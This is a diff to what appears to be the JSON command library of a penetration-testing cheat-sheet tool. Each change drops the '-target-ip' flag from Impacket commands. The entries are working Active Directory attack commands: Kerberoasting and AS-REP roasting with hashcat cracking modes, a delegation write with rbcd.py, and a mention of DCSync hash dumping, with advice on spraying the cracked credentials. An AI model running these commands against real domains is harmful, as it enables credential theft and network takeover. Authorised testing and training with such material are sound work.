@@ -15698,13 +15698,13 @@
     "useWhen": "nxc_plus is missing or errors"
    },
    {
-    "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -target-ip $DC_IP -request -outputfile kerb.txt",
+    "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerb.txt",
     "explanation": "Kerberoast every service account. Needs nothing on the box. Crack with hashcat -m 13100",
     "section": "FROM KALI · domain user",
     "env": "kali"
    },
    {
-    "cmd": "impacket-GetNPUsers '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -target-ip $DC_IP -request -format hashcat",
+    "cmd": "impacket-GetNPUsers '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -format hashcat",
     "explanation": "AS-REP roast every account without pre-auth, now that you can list users. hashcat -m 18200",
     "section": "FROM KALI · domain user",
     "env": "kali"
@@ -21410,7 +21410,7 @@
   ],
   "commands": [
    {
-    "cmd": "impacket-GetUserSPNs domain.local/user:password -dc-ip $DC_IP -target-ip $DC_IP",
+    "cmd": "impacket-GetUserSPNs domain.local/user:password -dc-ip $DC_IP",
     "explanation": "Lists USER accounts with a registered SPN - the Kerberoast targets. No -request here: that is the Kerberoasting card"
    },
    {
@@ -21418,7 +21418,7 @@
     "explanation": "Writes the domain user list to users.txt — the AS-REP command below needs it, and nothing earlier in the workflow created it"
    },
    {
-    "cmd": "impacket-GetNPUsers '<DOMAIN>'/ -usersfile users.txt -dc-ip $DC_IP -target-ip $DC_IP -no-pass -format hashcat | grep -v 'KDC_ERR'",
+    "cmd": "impacket-GetNPUsers '<DOMAIN>'/ -usersfile users.txt -dc-ip $DC_IP -no-pass -format hashcat | grep -v 'KDC_ERR'",
     "explanation": "Which accounts have pre-auth disabled (AS-REP roastable). Enumeration only here - the request, crack ladder and what to do with the result live on the roasting cards",
     "env": "kali"
    }
@@ -22470,7 +22470,7 @@
   "description": "The whole technique: request every SPN account's TGS, crack it escalating through rules, then cash the cracked service account in - Loot, spray, BloodHound - and use what its SPN says it runs.",
   "commands": [
    {
-    "cmd": "impacket-GetUserSPNs domain.local/user:password -dc-ip $DC_IP -target-ip $DC_IP -request -outputfile kerberoast.txt",
+    "cmd": "impacket-GetUserSPNs domain.local/user:password -dc-ip $DC_IP -request -outputfile kerberoast.txt",
     "explanation": "Requests a TGS for every user account carrying an SPN and writes the hashes to kerberoast.txt. \"[-] CCache file is not found. Skipping...\" is normal - no Kerberos ticket is loaded, so it uses the password. A hash cred active turns this into -hashes :NT",
     "section": "REQUEST",
     "env": "kali"
@@ -22573,7 +22573,7 @@
     ]
    },
    {
-    "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>' -hashes :'<NTHASH>' -dc-ip $DC_IP -target-ip $DC_IP -request -outputfile kerberoast.txt",
+    "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>' -hashes :'<NTHASH>' -dc-ip $DC_IP -request -outputfile kerberoast.txt",
     "explanation": "The same roast with an NT hash instead of a password - a dumped hash you never cracked still asks the DC for every TGS (mentor session AD06)",
     "section": "REQUEST",
     "env": "kali",
@@ -22993,7 +22993,7 @@
     "explanation": "Writes every domain user to users.txt — paste it into the Loot spray list too, so the vault keeps the accounts you have no credential for"
    },
    {
-    "cmd": "impacket-GetNPUsers domain.local/ -dc-ip $DC_IP -target-ip $DC_IP -usersfile users.txt -no-pass -format hashcat -outputfile asrep.txt",
+    "cmd": "impacket-GetNPUsers domain.local/ -dc-ip $DC_IP -usersfile users.txt -no-pass -format hashcat -outputfile asrep.txt",
     "explanation": "No credential needed - just names. -format hashcat matters, because the default output will not load into hashcat",
     "note": "users.txt comes from the Loot page: Export for spraying builds it from your saved credentials plus any usernames you paste in, and \"Copy as file\" gives you a heredoc to run in Kali. Fill it first with the --users-export command, or the list will only contain accounts you already have a credential for — which are the ones least worth spraying."
    },
@@ -23076,7 +23076,7 @@
   ],
   "alternatives": [
    {
-    "cmd": "impacket-GetNPUsers domain.local/user:password -dc-ip $DC_IP -target-ip $DC_IP -request",
+    "cmd": "impacket-GetNPUsers domain.local/user:password -dc-ip $DC_IP -request",
     "explanation": "The credentialed version: it enumerates candidate accounts from the directory instead of from your list",
     "note": "Use this in place of the users.txt run once you hold any domain credential - it covers accounts your name list never guessed."
    }
@@ -23934,7 +23934,7 @@
     "explanation": "Create a computer account you know the password for. This is the principal you will delegate FROM, and it works because MachineAccountQuota defaults to 10 for ordinary users"
    },
    {
-    "cmd": "python3 /usr/share/doc/python3-impacket/examples/rbcd.py -delegate-from 'FAKECOMP$' -delegate-to 'TARGET$' -action write domain.local/user:password -dc-ip $DC_IP -target-ip $DC_IP",
+    "cmd": "python3 /usr/share/doc/python3-impacket/examples/rbcd.py -delegate-from 'FAKECOMP$' -delegate-to 'TARGET$' -action write domain.local/user:password -dc-ip $DC_IP",
     "explanation": "Write the delegation attribute on the target so your fake computer is allowed to act on behalf of others to it. TARGET$ is the victim computer — note the trailing dollar on both names"
    },
    {
@@ -29506,13 +29506,13 @@
     "explanation": "SAM, LSA secrets and DCC2 remotely; on a DC, every domain hash (DCSync)"
    },
    {
-    "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -target-ip $DC_IP -request -outputfile kerb.txt",
+    "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerb.txt",
     "explanation": "Kerberoast every SPN account"
    }
   ],
   "alternatives": [
    {
-    "cmd": "impacket-GetNPUsers '<DOMAIN>'/ -dc-ip $DC_IP -target-ip $DC_IP -usersfile users.txt -no-pass -format hashcat",
+    "cmd": "impacket-GetNPUsers '<DOMAIN>'/ -dc-ip $DC_IP -usersfile users.txt -no-pass -format hashcat",
     "explanation": "AS-REP roast without a credential"
    },
    {
